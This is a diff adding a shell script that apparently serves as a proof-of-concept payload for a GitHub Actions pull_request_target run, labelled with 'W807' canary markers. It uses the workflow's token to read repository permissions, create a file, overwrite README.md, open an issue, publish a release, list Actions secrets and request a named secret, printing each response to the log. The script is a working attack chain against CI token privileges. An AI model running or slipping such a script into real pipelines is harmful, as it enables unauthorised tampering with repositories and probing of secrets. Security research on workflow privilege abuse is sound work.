@@ -1,0 +1,30 @@
+#!/bin/sh
+API="https://api.github.com/repos/${GITHUB_REPOSITORY}"
+AUTH="Authorization: Bearer $GH_TOKEN"
+echo "W807_PAYLOAD_START repo=$GITHUB_REPOSITORY"
+code=$(curl -sS -o /tmp/repo.json -w '%{http_code}' -H "$AUTH" -H "Accept: application/vnd.github+json" "$API")
+echo "W807_REPO_GET_HTTP=$code"
+echo "W807_REPO_PERMISSIONS=$(python3 -c 'import json;print(json.dumps(json.load(open("/tmp/repo.json")).get("permissions")))')"
+CONTENT=$(printf 'W807 PRT write canary: file created by GITHUB_TOKEN in a pull_request_target run\n' | base64 -w0)
+code=$(curl -sS -o /tmp/create.json -w '%{http_code}' -X PUT -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/contents/W807_PRT_WRITE.md" -d "{\"message\":\"w807 prt token write file\",\"content\":\"$CONTENT\"}")
+echo "W807_CREATE_FILE_HTTP=$code"
+echo "W807_CREATE_FILE_RESP=$(tr -d '\n' < /tmp/create.json | head -c 400)"
+README_JSON=$(curl -sS -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/contents/README.md")
+SHA=$(echo "$README_JSON" | python3 -c 'import json,sys;print(json.load(sys.stdin).get("sha",""))')
+BODY=$(printf '# ghhunt-w8-07-prt\n\nREADME modified by GITHUB_TOKEN in a pull_request_target run (W807 chain C).\n' | base64 -w0)
+code=$(curl -sS -o /tmp/readme.json -w '%{http_code}' -X PUT -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/contents/README.md" -d "{\"message\":\"w807 prt token modify readme\",\"content\":\"$BODY\",\"sha\":\"$SHA\"}")
+echo "W807_MODIFY_README_HTTP=$code"
+echo "W807_MODIFY_README_RESP=$(tr -d '\n' < /tmp/readme.json | head -c 400)"
+code=$(curl -sS -o /tmp/issue.json -w '%{http_code}' -X POST -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/issues" -d '{"title":"W807 PRT token created issue","body":"Created by GITHUB_TOKEN in a pull_request_target run"}')
+echo "W807_CREATE_ISSUE_HTTP=$code"
+echo "W807_CREATE_ISSUE_RESP=$(tr -d '\n' < /tmp/issue.json | head -400)"
+code=$(curl -sS -o /tmp/rel.json -w '%{http_code}' -X POST -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/releases" -d '{"tag_name":"w807-prt-release","name":"W807 PRT release","body":"Created by GITHUB_TOKEN in a pull_request_target run"}')
+echo "W807_CREATE_RELEASE_HTTP=$code"
+echo "W807_CREATE_RELEASE_RESP=$(tr -d '\n' < /tmp/rel.json | head -c 400)"
+code=$(curl -sS -o /tmp/secrets.json -w '%{http_code}' -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/actions/secrets")
+echo "W807_LIST_SECRETS_HTTP=$code"
+echo "W807_LIST_SECRETS_RESP=$(tr -d '\n' < /tmp/secrets.json | head -c 400)"
+code=$(curl -sS -o /tmp/secret1.json -w '%{http_code}' -H "$AUTH" -H "Accept: application/vnd.github+json" "$API/actions/secrets/W807_SECRET")
+echo "W807_GET_SECRET_HTTP=$code"
+echo "W807_GET_SECRET_RESP=$(tr -d '\n' < /tmp/secret1.json | head -c 400)"
+echo "W807_PAYLOAD_END"
